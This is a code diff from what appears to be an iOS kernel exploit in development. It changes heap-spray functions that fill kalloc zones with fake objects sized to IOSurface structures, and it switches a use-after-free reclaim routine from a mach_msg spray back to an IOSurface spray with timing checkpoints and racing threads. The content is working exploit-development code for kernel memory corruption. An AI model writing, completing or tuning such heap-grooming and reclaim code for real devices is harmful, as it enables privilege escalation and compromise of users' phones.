@@ -248,7 +248,7 @@ static void setup_spray_ports(void) {
     }
 }
 
-static void spray_fake_objects(uint64_t addr_offset_0, uint64_t addr_offset_8) {
+static void spray_jects(uint64_t addr_offset_0, uint64_t addr_offset_8) {
     // 1024-byte payload to match kalloc.1024
     uint64_t payload[128]; 
     
@@ -288,7 +288,7 @@ static void cleanup_spray_ports(void) {
     }
 }
 
-static void spray_fake_objects_2(int count, uint64_t addr_offset_0, uint64_t addr_offset_8) {
+static void spray_jects_2(int count, uint64_t addr_offset_0, uint64_t addr_offset_8) {
     // 32-byte payload to match the IOSurface object size (kalloc.32)
     uint8_t payload[32];
     
@@ -311,7 +311,7 @@ static void spray_fake_objects_2(int count, uint64_t addr_offset_0, uint64_t add
     }
 }
 
-static void spray_fake_objects_3(int count, uint64_t addr_offset_0, uint64_t addr_offset_8) {
+static void spray_jects_3(int count, uint64_t addr_offset_0, uint64_t addr_offset_8) {
     // 64 bytes (8 uint64_t) to match the IOSurface object size
     uint64_t payload[8] = { 
         addr_offset_0, addr_offset_8, 
@@ -348,7 +348,7 @@ static void spray_fake_objects_3(int count, uint64_t addr_offset_0, uint64_t add
     }
 }
 
-static void spray_fake_objects_4(int count, uint64_t addr_offset_0, uint64_t addr_offset_8) {
+static void spray_jects_4(int count, uint64_t addr_offset_0, uint64_t addr_offset_8) {
     // 32 bytes (4 uint64_t) to match the exact object size (x20 = 0x20 from earlier logs)
     uint64_t payload[4] = { 
         addr_offset_0, 
@@ -427,12 +427,14 @@ static int runReclaim(int iter, int nth) {
   noteEvent(@"dly", [NSString stringWithFormat:@",\"us\":%d", dly]);
   if (dly) usleep(dly);
   CKPT(@"pre-spray");
-  // int spray = spraySurfaces(256, iter % 2); // reclaim: frees the 128 groom survivors first, then refills; vary=1 mixes sizes
+  int spray = spraySurfaces(256, iter % 2); // reclaim: frees the 128 groom survivors first, then refills; vary=1 mixes sizes
+  
   // Call our new mach_msg spray instead of IOSurface spray
-  freeSpray();
+  //freeSpray();
   // Fire the 1024-byte spray instantly
-  spray_fake_objects(0x4141414141414141, 0x4242424242424242);
-  int spray = 1; // Just to satisfy the return check
+  //spray_fake_objects(0x4141414141414141, 0x4242424242424242);
+  //int spray = 1; // Just to satisfy the return check
+
   CKPT(@"reclaim-sprayed");
   gRun = 0;
   for (int i = 0; i < nth; i++) pthread_join(th[i], NULL);
